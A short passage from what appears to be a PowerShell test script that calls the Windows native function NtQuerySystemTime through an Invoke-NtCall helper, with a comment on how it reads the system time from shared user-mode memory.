     # -- ntdll Test: ntdll!NtQuerySystemTime (JMP trampoline - RtlQuerySystemTime - reads KUSER_SHARED_DATA usermode 0x7FFE0014)
     $fnArgs  = ([Marshal]::AllocHGlobal(8)), 0L
     Invoke-NtCall -Dll ntdll.dll -Function NtQuerySystemTime -Values $fnArgs | Out-Null
